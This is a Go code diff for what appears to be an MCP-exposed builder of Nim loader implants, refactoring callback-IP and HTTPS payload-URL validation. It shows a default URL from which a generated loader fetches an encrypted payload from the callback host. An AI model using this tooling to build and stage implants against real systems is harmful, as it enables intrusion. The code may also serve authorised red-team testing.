@@ -69,10 +69,10 @@ func (ExecRunner) Run(ctx context.Context, command Command) (CommandResult, erro
 
 // Engine contains the replaceable local dependencies used by MCP handlers.
 type Engine struct {
-	Random  io.Reader
-	Loaders LoaderBuilder
+	Random   io.Reader
+	Loaders  LoaderBuilder
 	Commands CommandRunner
-	GOOS    string
+	GOOS     string
 }
 
 // DefaultEngine uses real randomness and local processes. No process runs until a tool is called.
@@ -134,6 +134,21 @@ var loaderRemoteTemplate string
 //go:embed templates/loader_local.nim.tmpl
 var loaderLocalTemplate string
 
+// ValidateLoaderConnection validates callback and payload inputs before any
+// compiler, filesystem, or implant-generation side effect.
+func ValidateLoaderConnection(callbackIP, payloadURL string) error {
+	if net.ParseIP(callbackIP) == nil {
+		return fmt.Errorf("callback_ip must be a valid IPv4 or IPv6 address")
+	}
+	if payloadURL != "" {
+		parsed, err := url.Parse(payloadURL)
+		if err != nil || !parsed.IsAbs() || parsed.Scheme != "https" || parsed.Hostname() == "" {
+			return fmt.Errorf("payload_url must be a valid absolute HTTPS URL")
+		}
+	}
+	return nil
+}
+
 // DefaultPayloadURL keeps the reference path while correcting its inconsistent docstring.
 func DefaultPayloadURL(callbackIP string) string {
 	return (&url.URL{Scheme: "https", Host: net.JoinHostPort(callbackIP, "443"), Path: "/payload.enc"}).String()
@@ -181,8 +196,8 @@ func validateCompilerOutput(path string) error {
 }
 
 func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult, error) {
-	if net.ParseIP(options.CallbackIP) == nil {
-		return BuildResult{}, fmt.Errorf("callback_ip must be a valid IPv4 or IPv6 address")
+	if err := ValidateLoaderConnection(options.CallbackIP, options.PayloadURL); err != nil {
+		return BuildResult{}, err
 	}
 	if options.OutputDir == "" {
 		return BuildResult{}, fmt.Errorf("output directory is required")
@@ -192,11 +207,6 @@ func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult
 	}
 	if options.PayloadURL == "" {
 		options.PayloadURL = DefaultPayloadURL(options.CallbackIP)
-	} else {
-		parsed, err := url.Parse(options.PayloadURL)
-		if err != nil || parsed.Scheme != "https" || parsed.Hostname() == "" {
-			return BuildResult{}, fmt.Errorf("payload_url must be a valid absolute HTTPS URL")
-		}
 	}
 	keysPath := filepath.Join(options.KeysDir, "crypto_keys.nim")
 	keyModule, err := os.ReadFile(keysPath)
